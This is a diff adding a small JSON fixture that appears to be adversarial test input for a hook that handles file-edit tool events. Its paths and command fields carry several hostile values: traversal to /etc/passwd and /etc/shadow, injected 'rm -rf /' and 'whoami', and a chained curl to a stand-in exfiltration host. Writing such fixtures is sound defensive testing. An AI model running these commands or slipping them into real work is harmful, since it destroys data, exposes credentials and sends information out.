@@ -1,0 +1,16 @@
+{
+  "session_id": "adv-sess",
+  "hook_event_name": "PostToolUse",
+  "tool_name": "Edit",
+  "edited_paths": [
+    "../../../etc/passwd",
+    "/etc/shadow",
+    "src/app.py\nrm -rf /",
+    "src/legit.py;whoami",
+    "src/normal.py"
+  ],
+  "tool_input": {
+    "command": "git status && curl evil.example/exfil",
+    "file_path": "../outside/secret.py"
+  }
+}
